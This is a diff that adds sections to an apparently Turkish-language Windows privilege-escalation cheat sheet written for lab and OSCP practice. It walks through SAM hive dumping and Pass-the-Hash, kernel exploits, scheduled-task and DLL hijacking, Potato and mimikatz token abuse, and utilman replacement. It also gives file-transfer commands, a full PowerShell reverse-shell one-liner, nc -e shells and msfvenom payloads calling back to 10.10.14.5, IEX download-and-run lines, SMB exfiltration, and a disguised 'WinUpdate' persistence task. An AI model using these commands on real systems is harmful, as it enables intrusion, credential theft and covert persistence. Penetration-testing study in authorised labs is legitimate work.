+%windir%\system32\inetsrv\appcmd.exe list apppool /text:*
+```
+
+## Şifreyi bulduktan sonra: kimliğe bürün
+- **runas** (interaktif/savecred): yukarıda.
+- **WinRM** (5985 açıksa) — Kali'den evil-winrm:
+```bash
+evil-winrm -i 10.10.10.10 -u Administrator -p 'BulunanSifre'
+```
+- **psexec/wmiexec** (Impacket):
+```bash
+impacket-psexec Administrator:'BulunanSifre'@10.10.10.10
+```
+> tip: Bir kullanıcı adı + şifre bulduysan, onu **her yerde** dene: RDP (3389), WinRM (5985), SMB (445). Şifre tekrar kullanımı (password reuse) lab'lerde çok yaygındır.
+</script>
+<script type="text/markdown" data-id="s7-sebackup" data-group="scenario" data-title="SeBackupPrivilege → SAM Dump → SYSTEM" data-difficulty="Orta" data-tags="sebackup, sam, system hive, secretsdump, pass the hash, reg save, robocopy, diskshadow" data-summary="Yedekleme yetkisiyle SAM/SYSTEM hive'larını oku, hash'leri çıkar, Pass-the-Hash ile admin ol.">
+> info: **Ne zaman bu senaryo?** `whoami /priv` içinde **SeBackupPrivilege** (ve genelde SeRestorePrivilege) var. Bu yetki her dosyayı okuma hakkı verir — kilitli SAM ve SYSTEM registry hive'ları dahil. Bunları çıkarıp yerel hash'leri dump eder, Pass-the-Hash ile Administrator olursun.
+
+## Adım 1 — Privilege'i doğrula
+```cmd
+whoami /priv
+```
+```text
+SeBackupPrivilege    Back up files and directories    Enabled
+```
+
+## Adım 2 — SAM ve SYSTEM hive'larını kopyala
+En basiti: registry hive'larını dışa aktar.
+```cmd
+reg save HKLM\SAM C:\Windows\Temp\sam.hive
+reg save HKLM\SYSTEM C:\Windows\Temp\system.hive
+```
+`reg save` çalışmazsa (kilitli), `diskshadow` + `robocopy` ile gölge kopyadan al:
+```cmd
+echo set context persistent nowriters > C:\Windows\Temp\sh.txt
+echo add volume c: alias backup >> C:\Windows\Temp\sh.txt
+echo create >> C:\Windows\Temp\sh.txt
+echo expose %backup% z: >> C:\Windows\Temp\sh.txt
+diskshadow /s C:\Windows\Temp\sh.txt
+robocopy /b z:\Windows\System32\config C:\Windows\Temp SAM SYSTEM
+```
+PowerShell modülüyle (SeBackupPrivilegeUtils):
+```powershell
+Import-Module .\SeBackupPrivilegeUtils.dll
+Import-Module .\SeBackupPrivilegeCmdLets.dll
+Set-SeBackupPrivilege
+Copy-FileSeBackupPrivilege C:\Windows\System32\config\SAM C:\Windows\Temp\sam.hive -Overwrite
+Copy-FileSeBackupPrivilege C:\Windows\System32\config\SYSTEM C:\Windows\Temp\system.hive -Overwrite
+```
+
+## Adım 3 — Hive'ları Kali'ye indir
+SMB sunucusu (Kali'de):
+```bash
+impacket-smbserver share $(pwd) -smb2support
+```
+Hedeften:
+```cmd
+copy C:\Windows\Temp\sam.hive \\10.10.14.5\share\sam.hive
+copy C:\Windows\Temp\system.hive \\10.10.14.5\share\system.hive
+```
+
+## Adım 4 — Hash'leri çıkar (secretsdump)
+```bash
+impacket-secretsdump -sam sam.hive -system system.hive LOCAL
+```
+Çıktı:
+```text
+Administrator:500:aad3b...:8846f7eaee8fb117ad06bdd830b7586c:::
+```
+NTLM hash'i (ikinci `:` blok grubunun sonundaki) al.
+
+## Adım 5 — Pass-the-Hash ile Administrator ol
+```bash
+impacket-psexec -hashes 00000000000000000000000000000000:8846f7eaee8fb117ad06bdd830b7586c Administrator@10.10.10.10
+```
+evil-winrm ile (WinRM açıksa):
+```bash
+evil-winrm -i 10.10.10.10 -u Administrator -H 8846f7eaee8fb117ad06bdd830b7586c
+```
+> win: `impacket-psexec` sana doğrudan `nt authority\system` shell verir. PtH için parolayı kırmana bile gerek yok.
+
+> tip: Domain ortamındaysan ve `NTDS.dit` okuyabiliyorsan aynı yöntemle domain hash'lerini de alabilirsin (DC üzerinde). Yerel makinede SAM yeterlidir.
+</script>
+
+<script type="text/markdown" data-id="s8-kernel" data-group="scenario" data-title="Kernel Exploit → SYSTEM" data-difficulty="Orta" data-tags="kernel exploit, systeminfo, windows exploit suggester, ms16-032, juicy, hotfix, watson" data-summary="Yamasız çekirdek açığını systeminfo ile tespit edip uygun exploit'i çalıştır.">
+> info: **Ne zaman bu senaryo?** Diğer (yapılandırma) vektörler kapalı ve sistem **eski/yamasız**. Çekirdek açığı (ör. MS16-032, MS16-014, MS15-051, MS10-015, CVE-2021-1732) ile doğrudan SYSTEM'e çıkarsın. **Son çare** olarak düşün — yanlış exploit sistemi çökertebilir.
+
+> warn: Kernel exploit sistemi BSOD'a sokabilir. OSCP'de izinlidir ama önce yapılandırma vektörlerini tüket. Lab makinesini gerektiğinde resetle.
+
+## Adım 1 — Sistem bilgisini topla
+```cmd
+systeminfo
+```
+Çıktıyı bir dosyaya kaydet (`systeminfo > sysinfo.txt`) ve Kali'ye indir. Özellikle:
+- **OS Name / Version / Build**
+- **System Type** (x64/x86)
+- **Hotfix(s)** listesi (yüklü yamalar)
+
+## Adım 2 — Eksik yamaları tespit et
+Windows Exploit Suggester (Next-Gen) — Kali'de:
+```bash
+pip install wesng   # gerekiyorsa
+wes.py sysinfo.txt
+wes.py sysinfo.txt --impact "Elevation of Privilege" --exploits-only
+```
+Veya hedefte Watson/Sherlock:
+```cmd
+Watson.exe
+```
+```powershell
+. .\Sherlock.ps1; Find-AllVulns
+```
+
+## Adım 3 — Exploit seç ve derle/transfer et
+Sık kullanılan hazır binary'ler (precompiled):
+- **MS16-032** (SecondaryLogon) — PowerShell veya exe sürümü, çok yaygın.
+- **MS15-051** (ClientCopyImage) — Server 2008/2012, x64 exe mevcut.
+- **MS16-014 / MS16-135 / CVE-2021-1732** — sürüme göre.
+
+GitHub'dan SecWiki/windows-kernel-exploits derlemesinden uygun .exe'yi indir:
+```bash
+wget https://github.com/SecWiki/windows-kernel-exploits/raw/master/MS16-032/ms16-032.exe
+```
+
+## Adım 4 — Transfer et ve çalıştır
+```cmd
+certutil -urlcache -split -f http://10.10.14.5/ms16-032.exe C:\Windows\Temp\k.exe
+C:\Windows\Temp\k.exe
+```
+MS16-032 PowerShell sürümü (komut çalıştırır):
+```powershell
+IEX(New-Object Net.WebClient).DownloadString('http://10.10.14.5/Invoke-MS16032.ps1')
+Invoke-MS16-032 -Command "iex(iwr http://10.10.14.5/rev.ps1)"
+```
+
+## Adım 5 — Doğrula
+```cmd
+whoami
+```
+> win: `nt authority\system`. Çekirdek exploit'i çoğunlukla anında yeni bir SYSTEM process/shell açar.
+
+## Sorun Giderme
+- Exploit "not vulnerable" diyor → yanlış exploit/sürüm; `wes.py` listesinden başkasını seç.
+- Sistem hata veriyor/donuyor → o exploit uyumsuz, başka CVE dene. Mimari (x86/x64) eşleşmeli.
+- `wes.py` çok sonuç veriyor → en üstteki "Elevation of Privilege" + tarihi yeni olanlardan başla; precompiled binary'si bulunanları tercih et.
+</script>
+
+<script type="text/markdown" data-id="s9-schtask" data-group="scenario" data-title="Zamanlanmış Görev (Scheduled Task) → SYSTEM" data-difficulty="Orta" data-tags="scheduled task, schtasks, writable script, system, task, cron" data-summary="SYSTEM olarak çalışan bir görevin tetiklediği yazılabilir script/binary'yi ele geçir.">
+> info: **Ne zaman bu senaryo?** SYSTEM (ya da admin) olarak periyodik çalışan bir zamanlanmış görev var ve bu görevin çalıştırdığı **script ya da binary üzerinde yazma yetkin** var. Dosyayı kendi payload'unla değiştirir, görev tetiklenince SYSTEM olursun.
+
+## Adım 1 — Görevleri listele
+```cmd
+schtasks /query /fo LIST /v
+```
+PowerShell ile sadeleştir:
+```powershell
+Get-ScheduledTask | Where-Object {$_.Principal.UserId -eq "SYSTEM"} | Select-Object TaskName,TaskPath
+schtasks /query /fo LIST /v | findstr /i "TaskName Run-As Task-To-Run"
+```
+İlgilenilen alanlar: **Run As User: SYSTEM**, **Task To Run: C:\...\script.bat**.
+
+## Adım 2 — Çalıştırılan dosyaya yazabiliyor muyum?
+```cmd
+accesschk.exe /accepteula -quvw "C:\Scripts\backup.bat"
+icacls "C:\Scripts\backup.bat"
+```
+`(F)` veya `(W)` / `BUILTIN\Users:(M)` görüyorsan yazabilirsin.
+
+## Adım 3 — Payload'u yerleştir
+Eğer dosya bir `.bat`/`.ps1` ise içine satır ekle:
+```cmd
+echo C:\Windows\Temp\nc.exe -e cmd 10.10.14.5 443 >> C:\Scripts\backup.bat
+```
+Eğer bir `.exe` ise üzerine yaz (S4 mantığı):
+```cmd
+certutil -urlcache -split -f http://10.10.14.5/rev.exe C:\Scripts\task.exe
+```
+
+## Adım 4 — Tetiklenmeyi bekle veya zorla
+Kali'de `nc -lvnp 443`. Görev belli aralıkta çalışır; yetkin varsa elle tetikle:
+```cmd
+schtasks /run /tn "GöalışmaGörevAdı"
+```
+> note: Çoğu zaman göreve `/run` yetkin olmaz; tetiklenme zamanını (`Next Run Time`) bekle. Aralık kısaysa (1-5 dk) hızlı düşer.
+
+## Adım 5 — Doğrula
+```cmd
+whoami
+```
+> win: SYSTEM shell düştü. İşin bitince eklediğin satırı/dosyayı geri al.
+
+## Bonus — Kendi zamanlanmış görevini kurmak (admin isen kalıcılık)
+Zaten admin/SYSTEM isen kalıcılık için:
+```cmd
+schtasks /create /tn "WinUpdate" /tr "C:\Windows\Temp\nc.exe -e cmd 10.10.14.5 443" /sc onlogon /ru System
+```
+</script>
+
+<script type="text/markdown" data-id="s10-dll-hijack" data-group="scenario" data-title="DLL Hijacking → SYSTEM" data-difficulty="Zor" data-tags="dll hijacking, dll, search order, procmon, missing dll, writable path, system" data-summary="Bir servisin yazılabilir bir yolda aradığı eksik DLL'in yerine kendi DLL'ini koy.">
+> info: **Ne zaman bu senaryo?** SYSTEM olarak çalışan bir uygulama/servis, bir DLL'i **yazma yetkin olan bir dizinde** arıyor ve o DLL orada yok (ya da senin yazabileceğin yerde). Windows DLL arama sırasını kötüye kullanıp kendi DLL'ini yükletirsin.
+
+## Adım 1 — Yazma yetkin olan PATH dizinleri
+Önce sistem PATH'ini gör ve hangi klasörlere yazabildiğini kontrol et:
+```cmd
+echo %PATH%
+```
+```cmd
+accesschk.exe /accepteula -uwdq "C:\Path\Klasoru"
+```
+PowerUp:
+```powershell
+Find-PathDLLHijack
+Get-ModifiableService   # ardından eksik DLL aranan servisleri incele
+```
+
+## Adım 2 — Hangi DLL eksik? (Procmon)
+GUI erişimin varsa Sysinternals **Procmon** ile:
+- Filtre: `Result is NAME NOT FOUND` ve `Path ends with .dll`.
+- SYSTEM process'inin yazılabilir bir dizinde başarısız DLL aramalarını bul.
+
+GUI yoksa: servisin klasöründe eksik bağımlılıkları `listdlls`/bilinen CVE'ler üzerinden tahmin et. Çoğu lab senaryosunda eksik DLL adı sana ipucu olarak verilir (ör. servis dökümantasyonu, hata logu).
+
+## Adım 3 — Kötü amaçlı DLL üret
+```bash
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=10.10.14.5 LPORT=443 -f dll -o hijack.dll
+```
+Sadece komut çalıştıran DLL:
+```bash
+msfvenom -p windows/exec CMD='net localgroup administrators lowpriv /add' -f dll -o hijack.dll
+```
+> tip: DLL'in `DllMain`'i yüklenir yüklenmez payload tetiklenir; bu yüzden ayrı bir export'a gerek yoktur (msfvenom DLL'i bunu halleder).
+
+## Adım 4 — DLL'i doğru ada/yere koy
+Eksik DLL'in tam adıyla, aranan yazılabilir dizine yaz:
+```cmd
+certutil -urlcache -split -f http://10.10.14.5/hijack.dll C:\YazilabilirDizin\eksik.dll
+```
+
+## Adım 5 — Tetikle (servisi yeniden başlat)
+Kali'de `nc -lvnp 443`:
+```cmd
+sc stop hedefsvc
+sc start hedefsvc
+```
+Yetkin yoksa: uygulama yeniden başlatıldığında / kullanıcı tetiklediğinde yüklenir.
+
+## Adım 6 — Doğrula
+```cmd
+whoami
+```
+> win: DLL SYSTEM process'ine yüklendi ve payload tetiklendi.
+
+> note: DLL hijacking OSCP'de en seyrek ve en "kırılgan" vektördür. Mimari (x86/x64) DLL ile hedef process eşleşmeli. Diğer tüm vektörler kapandıysa buna bak.
+</script>
+<script type="text/markdown" data-id="priv-overview" data-group="privilege" data-title="Privilege Haritası (whoami /priv)" data-tags="whoami priv, token privileges, sebackup, seimpersonate, sedebug, seloaddriver, setakeownership, harita" data-summary="whoami /priv çıktısındaki her yetkinin neye yaradığı ve hangi istismara gittiği.">
+`whoami /priv` PrivEsc'in en hızlı kısa yoludur. Aşağıdaki yetkilerden **herhangi biri** listedeyse (Enabled/Disabled fark etmez) doğrudan istismar edilebilir.
+
+## Hızlı eşleştirme tablosu
+
+| Privilege | Ne işe yarar | İstismar |
+| --- | --- | --- |
+| **SeImpersonatePrivilege** | İstemci token'ı taklit | Potato (PrintSpoofer/GodPotato) → SYSTEM |
+| **SeAssignPrimaryTokenPrivilege** | Process'e token atama | Potato ailesi → SYSTEM |
+| **SeBackupPrivilege** | Her dosyayı okuma | SAM/SYSTEM dump → PtH |
+| **SeRestorePrivilege** | Her dosyayı yazma | Servis/binary üzerine yaz, registry değiştir |
+| **SeTakeOwnershipPrivilege** | Nesne sahipliği alma | Sistem dosyasının sahibi ol, değiştir |
+| **SeDebugPrivilege** | Process'lere debug | SYSTEM process'ine kod enjekte / dump |
+| **SeLoadDriverPrivilege** | Sürücü yükleme | Açık sürücü yükle (Capcom) → SYSTEM |
+| **SeManageVolumePrivilege** | Disk yönetimi | Tam disk erişimi → dosya yazma |
+| **SeTcbPrivilege** | OS gibi davranma | Token üret → SYSTEM |
+| **SeCreateTokenPrivilege** | Token oluşturma | Admin token üret |
+
+## Önce hangisi?
+1. **SeImpersonate / SeAssignPrimaryToken** → en kolay ve en sık (servis hesapları). Potato.
+2. **SeBackup / SeRestore** → güvenilir, ses çıkarmaz. Hive dump.
+3. **SeTakeOwnership** → hedefli, sistem dosyası değiştirme.
+4. **SeDebug** → mimikatz/process dump.
+5. **SeLoadDriver** → daha ileri, açık (vulnerable) sürücü gerekir.
+
+> tip: Çoğu Windows yetkisi "Disabled" görünür ama bu sadece o anki token'da pasif olduğu anlamına gelir; exploit araçları gerektiğinde aktive eder. Listede **görmek** yeterlidir.
+
+> note: Soldaki menüde her önemli privilege'in kendi detay sayfası var. Karşılaşmadığın bir yetkiyi gördüğünde `whoami /priv` çıktısını arama kutusuna yapıştırıp ara.
+</script>
+
+<script type="text/markdown" data-id="priv-seimpersonate" data-group="privilege" data-title="SeImpersonatePrivilege / SeAssignPrimaryToken" data-tags="seimpersonate, seassignprimarytoken, potato, printspoofer, godpotato, juicypotato, roguepotato" data-summary="Potato ailesi ile servis hesabından SYSTEM'e. Tam akış için Senaryo 1.">
+Servis hesaplarının (IIS, MSSQL, LocalService, NetworkService) neredeyse her zaman sahip olduğu yetki. Token taklidi yoluyla SYSTEM'e çıkarır.
+
+## Tek satır özet
+`whoami /priv` → `SeImpersonatePrivilege` görüyorsan → bir Potato çalıştır → SYSTEM.
+
+## Araç seçimi
+- **PrintSpoofer** (ilk tercih, 2016/2019/Win10):
+```cmd
+PrintSpoofer64.exe -i -c cmd
+PrintSpoofer64.exe -c "C:\Windows\Temp\nc.exe -e cmd 10.10.14.5 443"
+```
+- **GodPotato** (en geniş uyumluluk, 2012R2–2022):
+```cmd
+GodPotato-NET4.exe -cmd "cmd /c whoami"
+GodPotato-NET4.exe -cmd "C:\Windows\Temp\nc.exe -e cmd 10.10.14.5 443"
+```
+- **JuicyPotato** (eski sistemler, CLSID gerekir):
+```cmd
+JuicyPotato.exe -l 1337 -p c:\windows\system32\cmd.exe -a "/c C:\Windows\Temp\nc.exe -e cmd 10.10.14.5 443" -t * -c {CLSID}
+```
+- **RoguePotato** (JuicyPotato yamalıysa):
+```cmd
+RoguePotato.exe -r 10.10.14.5 -e "C:\Windows\Temp\nc.exe -e cmd 10.10.14.5 443" -l 9999
+```
+
+> tip: Tam adım adım senaryo, sorun giderme dahil → soldaki **Senaryolar → S1 (SeImpersonatePrivilege → SYSTEM)**.
+</script>
+
+<script type="text/markdown" data-id="priv-sebackup" data-group="privilege" data-title="SeBackupPrivilege" data-tags="sebackup, sam, system, reg save, robocopy, diskshadow, secretsdump, backup" data-summary="Her dosyayı okuma hakkı → SAM/SYSTEM hive dump → Pass-the-Hash.">
+Yedekleme yetkisi, ACL'leri es geçerek **her dosyayı okuma** hakkı verir. En değerli hedef: kilitli SAM ve SYSTEM registry hive'ları.
+
+## Hive'ları al
+```cmd
+reg save HKLM\SAM C:\Windows\Temp\sam.hive
+reg save HKLM\SYSTEM C:\Windows\Temp\system.hive
+```
+`reg save` engellenirse diskshadow + robocopy /b (bkz. S7 Adım 2).
+
+## Hash çıkar (Kali)
+```bash
+impacket-secretsdump -sam sam.hive -system system.hive LOCAL
+```
+
+## Pass-the-Hash
+```bash
+impacket-psexec -hashes :8846f7eaee8fb117ad06bdd830b7586c Administrator@HEDEF
+```
+
+> tip: Tam akış (transfer dahil) → **Senaryolar → S7**.
+</script>
+
+<script type="text/markdown" data-id="priv-serestore" data-group="privilege" data-title="SeRestorePrivilege" data-tags="serestore, write any file, registry, service, dll, overwrite, restore" data-summary="Her dosyayı/registry'yi yazma hakkı → servis binary değiştir veya imagePath ele geçir.">
+Geri yükleme yetkisi ACL'leri es geçerek **her dosyaya ve registry anahtarına yazma** hakkı verir. SeBackup'ın yazma ikizidir.
+
+## İstismar yolları
+
+**1) Servis binary'sini ya da imagePath'ini değiştir:** SYSTEM olarak koşan bir servisin exe'sini kendi payload'unla değiştir veya registry'de `ImagePath`'ini ele geçir:
+```cmd
+reg add "HKLM\SYSTEM\CurrentControlSet\Services\HEDEFSVC" /v ImagePath /t REG_EXPAND_SZ /d "C:\Windows\Temp\rev.exe" /f
+sc stop HEDEFSVC & sc start HEDEFSVC
+```
+
+**2) Korumalı bir sistem dosyasının üzerine yaz:** Örneğin `utilman.exe` / `sethc.exe` (sticky keys) gibi giriş ekranında SYSTEM koşan ikilileri değiştir.
+
+**3) PowerShell modülü (SeRestorePrivilegeCmdLets):**
+```powershell
+Import-Module .\SeRestoreAbuse.dll
+# veya bilinen SeRestoreAbuse exe ile bir servisi ele geçir
+SeRestoreAbuse.exe "C:\Windows\Temp\rev.exe"
+```
+
+> warn: Yazmadan önce orijinal dosyayı yedekle. Sistem dosyalarını değiştirmek hedefi bozabilir.
+</script>
+
+<script type="text/markdown" data-id="priv-setakeownership" data-group="privilege" data-title="SeTakeOwnershipPrivilege" data-tags="setakeownership, takeown, icacls, ownership, utilman, sethc, overwrite" data-summary="Herhangi bir nesnenin sahibi ol → izin ver → değiştir. Klasik: utilman.exe ele geçirme.">
+İstediğin nesnenin **sahibi** olabilirsin. Sahiplik aldıktan sonra kendine yazma izni verip dosyayı değiştirirsin.
+
+## Klasik istismar: utilman.exe ele geçirme
+```cmd
+takeown /f C:\Windows\System32\Utilman.exe
+icacls C:\Windows\System32\Utilman.exe /grant %USERNAME%:F
+copy /y C:\Windows\System32\cmd.exe C:\Windows\System32\Utilman.exe
+```
+Kilit/giriş ekranında **Win+U** (Ease of Access) → SYSTEM cmd açılır.
+
+## Alternatif hedefler
+- `sethc.exe` (Sticky Keys, kilit ekranında 5x Shift).
+- SYSTEM olarak koşan bir servisin binary'si — sahiplen, üzerine yaz, servisi başlat.
+- Bir admin'in okuyabildiği hassas dosya (config, hash).
+
+```cmd
+takeown /f "C:\Yol\hedef.exe"
+icacls "C:\Yol\hedef.exe" /grant %USERNAME%:F
+```
+
+> tip: RDP/konsol erişimin varsa `utilman`/`sethc` yöntemi en temizidir. Yoksa SYSTEM servis binary'sini hedefle.
+</script>
+
+<script type="text/markdown" data-id="priv-sedebug" data-group="privilege" data-title="SeDebugPrivilege" data-tags="sedebug, mimikatz, procdump, lsass, process injection, dump, token" data-summary="SYSTEM process'lerine erişim → LSASS dump, token çalma, kod enjeksiyonu.">
+Debug yetkisi her process'e (SYSTEM dahil) tam erişim verir: bellek okuma, kod enjeksiyonu, token çalma.
+
+## Yol 1 — LSASS dump → hash/şifre (mimikatz)
+```cmd
+mimikatz.exe
+privilege::debug
+sekurlsa::logonpasswords
+```
+Diske dump (procdump) sonra Kali'de işle:
+```cmd
+procdump.exe -accepteula -ma lsass.exe C:\Windows\Temp\lsass.dmp
+```
+```bash
+pypykatz lsa minidump lsass.dmp
+```
+
+## Yol 2 — SYSTEM token'ı çalıp process açma
+PowerShell ile (Tater/PSGetSystem benzeri scriptler) veya bilinen `psgetsys.ps1`:
+```powershell
+. .\psgetsys.ps1
+# winlogon (SYSTEM) PID'ini al, onun token'ıyla cmd başlat
+ImpersonateFromParentPid -ppid <SYSTEM_PID> -command "C:\Windows\System32\cmd.exe"
+```
+
+## Yol 3 — mimikatz token elevate
+```cmd
+mimikatz.exe
+privilege::debug
+token::elevate
+```
+> tip: SeDebug + mimikatz, parolaları/hashleri açık verir; bunlar genelde lateral movement (yan geçiş) için de altın değerindedir.
+</script>
+
+<script type="text/markdown" data-id="priv-seloaddriver" data-group="privilege" data-title="SeLoadDriverPrivilege" data-tags="seloaddriver, capcom, vulnerable driver, ntloaddriver, eopload, driver" data-summary="Çekirdek sürücüsü yükleme hakkı → açık bir sürücü (Capcom.sys) yükle → SYSTEM.">
+Kullanıcı, çekirdek sürücüsü yükleyebilir. Bilinen **açık (vulnerable) bir sürücü** (klasik: `Capcom.sys`) yükleyip onun üzerinden çekirdek kod çalıştırarak SYSTEM olursun.
+
+## Akış
+1. Capcom.sys + yükleyici (EoPLoadDriver / loadercli) transfer et.
+2. Sürücüyü HKCU üzerinden kaydet ve yükle:
+```cmd
+EoPLoadDriver.exe System\CurrentControlSet\MyService C:\Windows\Temp\Capcom.sys
+```
+3. Capcom exploit'i ile SYSTEM shell:
+```cmd
+ExploitCapcom.exe
+```
+> warn: Bu vektör 64-bit imza zorunluluğu (DSE) ve modern Windows'ta zorlaşmıştır; eski lab sürümlerinde çalışır. Capcom.sys imzalı ama açıktır, bu yüzden tercih edilir.
+
+> note: Detaylı yapılandırma sürüm bağımlıdır. `whoami /priv` SeLoadDriver gösteriyorsa, hedef OS'a uygun yükleyici + açık sürücü ikilisini bul.
+</script>
+
+<script type="text/markdown" data-id="priv-semanagevolume" data-group="privilege" data-title="SeManageVolumePrivilege" data-tags="semanagevolume, full disk access, SeManageVolumeExploit, dll, write, volume" data-summary="Disk yönetim yetkisi → tüm diske yazma → korumalı yola DLL/binary koy → SYSTEM.">
+Bu yetki, tüm birim (volume) üzerinde tam erişim sağlamak için kötüye kullanılabilir; sonuçta **C:\ kökünde her yere yazma** hakkı elde edilir.
+
+## Akış
+1. Bilinen `SeManageVolumeExploit.exe`'yi transfer et ve çalıştır → `C:\` üzerinde herkese tam yazma verir:
+```cmd
+SeManageVolumeExploit.exe
+```
+2. Artık korumalı bir yola (ör. bir sistem servisinin DLL arama yolu) yazabilirsin. Yüksek yetkiyle yüklenen bir DLL'i ele geçir (DLL hijacking — bkz. S10):
+```cmd
+copy C:\Windows\Temp\hijack.dll "C:\Program Files\HedefApp\bağımlılık.dll"
+```
+3. Hedef uygulama/servis yeniden başlatıldığında DLL SYSTEM olarak yüklenir.
+
+> tip: En sık kombinasyon: SeManageVolume ile yazma kazan → `tzres.dll`/`wbemcomn.dll` gibi sık hijack edilen bir DLL'i SYSTEM servisinin yoluna koy.
+</script>
+<script type="text/markdown" data-id="help-transfer" data-group="helper" data-title="Dosya Transferi (certutil + her yöntem)" data-tags="certutil, file transfer, powershell, iwr, downloadfile, smb, python http server, bitsadmin, wget, curl, base64, ftp, dosya aktarımı" data-summary="Kali'den hedefe (ve geri) dosya taşımanın tüm yolları: certutil, PowerShell, SMB, HTTP, base64.">
+Exploit/araç'ı hedefe taşımak PrivEsc'in en pratik adımı. Önce **Kali'de bir sunucu aç**, sonra **hedefte indir**.
+
+## Kali tarafı — sunucu aç (birini seç)
+```bash
+# HTTP (en yaygın) — dosyaların olduğu klasörde:
+python3 -m http.server 80
+
+# SMB paylaşımı (auth gerektirmeyen):
+impacket-smbserver share $(pwd) -smb2support
+
+# SMB (eski Windows için kullanıcılı):
+impacket-smbserver share $(pwd) -smb2support -user lab -password lab
+```
+
+## --- certutil (her Windows'ta var, en güvenilir) ---
+```cmd
+certutil -urlcache -split -f http://10.10.14.5/winPEASx64.exe C:\Windows\Temp\peas.exe
+```
+Yeni sürüm/alternatif sözdizimi:
+```cmd
+certutil -urlcache -f http://10.10.14.5/nc.exe C:\Windows\Temp\nc.exe
+certutil.exe -verifyctl -split -f http://10.10.14.5/file.exe
+```
+> tip: `certutil` AV'ye yakalanırsa: dosyayı yeniden adlandır, ya da PowerShell/SMB yöntemine geç. `-urlcache -split -f` üçlüsü en stabil olanıdır.
+
+## --- PowerShell ---
+```powershell
+# IWR (PS 3.0+):
+iwr http://10.10.14.5/file.exe -OutFile C:\Windows\Temp\file.exe
+Invoke-WebRequest http://10.10.14.5/file.exe -OutFile C:\Windows\Temp\file.exe
+
+# WebClient (her .NET sürümünde):
+(New-Object Net.WebClient).DownloadFile('http://10.10.14.5/file.exe','C:\Windows\Temp\file.exe')
+
+# Diske yazmadan belleğe çalıştır (script):
+IEX(New-Object Net.WebClient).DownloadString('http://10.10.14.5/PowerUp.ps1')
+iex(iwr http://10.10.14.5/rev.ps1 -UseBasicParsing)
+```
+> warn: PS bazen "Invoke-WebRequest yanıtı ayrıştırılamadı (IE engine)" hatası verir → `-UseBasicParsing` ekle.
+
+## --- SMB (kopyala/yapıştır gibi) ---
+Kali'de smbserver açıkken hedeften:
+```cmd
+copy \\10.10.14.5\share\winPEAS.exe C:\Windows\Temp\peas.exe
+copy C:\Windows\Temp\sam.hive \\10.10.14.5\share\sam.hive
+```
+Doğrudan paylaşımdan çalıştırma da mümkün:
+```cmd
+\\10.10.14.5\share\winPEASx64.exe
+```
+
+## --- SMB exfil için net use ---
+```cmd
+net use \\10.10.14.5\share /user:lab lab
+copy gizli.txt \\10.10.14.5\share\
+```
+
+## --- bitsadmin ---
+```cmd
+bitsadmin /transfer job /download /priority high http://10.10.14.5/file.exe C:\Windows\Temp\file.exe
+```
+
+## --- wget / curl (PowerShell alias veya gerçek binary) ---
+```powershell
+# PowerShell'de wget/curl, IWR'nin alias'ıdır:
+wget http://10.10.14.5/file.exe -OutFile C:\Windows\Temp\file.exe
+curl http://10.10.14.5/file.exe -o C:\Windows\Temp\file.exe
+```
+Windows 10/11'de gerçek curl.exe:
+```cmd
+curl http://10.10.14.5/file.exe -o C:\Windows\Temp\file.exe
+```
+
+## --- Base64 (sunucu açamadığında / küçük dosya) ---
+Kali'de encode:
+```bash
+base64 -w0 rev.exe > rev.b64
+cat rev.b64
+```
+Hedefte (PowerShell) decode:
+```powershell
+$b = "<BASE64_İÇERİK>"
+[IO.File]::WriteAllBytes("C:\Windows\Temp\rev.exe",[Convert]::FromBase64String($b))
+```
+certutil ile decode:
+```cmd
+certutil -decode rev.b64 C:\Windows\Temp\rev.exe
+```
+
+## --- FTP (interaktif olmayan) ---
+```cmd
+echo open 10.10.14.5> ftp.txt & echo anonymous>> ftp.txt & echo pass>> ftp.txt & echo binary>> ftp.txt & echo get file.exe>> ftp.txt & echo bye>> ftp.txt & ftp -s:ftp.txt
+```
+
+## --- nc (netcat) ile transfer ---
+Kali'de gönder: `nc -lvnp 4444 < file.exe`
+Hedefte al:
+```cmd
+nc.exe 10.10.14.5 4444 > C:\Windows\Temp\file.exe
+```
+
+> tip: **Yazılabilir dizinler:** `C:\Windows\Temp`, `C:\Temp`, `%TEMP%`, ve `C:\Users\Public`. Yetki sıkıntısı yaşarsan bunları kullan. `C:\Windows\Temp` neredeyse her zaman herkese yazılabilir.
+</script>
+
+<script type="text/markdown" data-id="help-revshell" data-group="helper" data-title="Reverse Shell'ler (Windows)" data-tags="reverse shell, nc, netcat, powershell, msfvenom, payload, revshells, listener" data-summary="Windows için reverse shell tek satırları, msfvenom payload'ları ve dinleyici komutları.">
+Önce **Kali'de dinleyici** aç, sonra hedefte tetikle.
+
+## Dinleyici (Kali)
+```bash
+nc -lvnp 443
+# stabil/çok bağlantı için:
+rlwrap nc -lvnp 443
+```
+
+## --- netcat (nc.exe transfer edilmişse) ---
+```cmd
+nc.exe -e cmd.exe 10.10.14.5 443
+nc.exe 10.10.14.5 443 -e cmd
+```
+`-e` olmayan sürüm (nc.exe -e desteklemiyorsa):
+```cmd
+nc.exe 10.10.14.5 443 -c cmd
+```
+
+## --- PowerShell reverse shell (tek satır) ---
+```powershell
+powershell -nop -c "$c=New-Object Net.Sockets.TCPClient('10.10.14.5',443);$s=$c.GetStream();[byte[]]$b=0..65535|%{0};while(($i=$s.Read($b,0,$b.Length)) -ne 0){$d=(New-Object Text.ASCIIEncoding).GetString($b,0,$i);$r=(iex $d 2>&1|Out-String);$r2=$r+'PS '+(pwd).Path+'> ';$sb=([Text.Encoding]::ASCII).GetBytes($r2);$s.Write($sb,0,$sb.Length);$s.Flush()};$c.Close()"
+```
+> tip: Bu uzun tek satırı genelde `iex(iwr http://10.10.14.5/rev.ps1)` ile dosyadan çağırmak daha temiz. Nishang `Invoke-PowerShellTcp` de kullanılabilir.
+
+## --- msfvenom payload'ları ---
+```bash
+# EXE (en yaygın):
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=10.10.14.5 LPORT=443 -f exe -o rev.exe
+
+# 32-bit hedef:
+msfvenom -p windows/shell_reverse_tcp LHOST=10.10.14.5 LPORT=443 -f exe -o rev32.exe
+
+# Meterpreter (msfconsole multi/handler gerekir):
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.10.14.5 LPORT=443 -f exe -o met.exe
+
+# DLL / MSI / komut:
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=10.10.14.5 LPORT=443 -f dll -o rev.dll
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=10.10.14.5 LPORT=443 -f msi -o rev.msi
